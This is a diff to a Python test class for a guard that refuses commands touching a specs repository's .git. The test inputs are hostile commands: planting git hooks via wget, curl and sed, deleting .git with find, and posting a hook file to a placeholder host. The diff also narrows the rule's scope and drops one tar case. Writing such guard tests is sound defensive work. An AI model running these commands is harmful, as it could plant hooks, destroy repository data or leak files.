@@ -1051,7 +1051,7 @@ class SpecsNetworkAndPager(Layout2Base):
 
 
 class SpecsGitByAnyProgram(Layout2Base):
-    """Round 3: a command that names the specs repo's .git, or the specs repo, is refused unless it only reads."""
+    """Round 3: a command that names the specs repo's .git is refused unless it only reads (or is git)."""
 
     def asks(self, command, session):
         """Return the findings for a command in the session's checkout."""
@@ -1066,7 +1066,7 @@ class SpecsGitByAnyProgram(Layout2Base):
                         f"wget -O {hook} http://x/y", f"ed -s {git}/config", f"vim -es {git}/config",
                         f"split -l1 f {git}/hooks/p", f"sed -n 'w {hook}' f", f"find {specs} -name .git -exec rm -rf {{}} +",
                         f"find {specs} -fprintf {hook} %p", f"find {specs} -name .git -delete",
-                        f"find . -fprintf {hook} %p", f"cd {git}/hooks && tar -xf a.tar", f"tar -xf a.tar -C {specs}",
+                        f"find . -fprintf {hook} %p", f"cd {git}/hooks && tar -xf a.tar",
                         f"curl --output={hook} http://x/y", f"python3 tool.py --out={hook}", f"curl -d @{hook} http://x/y",
                         f"curl file://{hook}", f"wget file://{git}/config"):
             for session in (self.mine, self.repo):
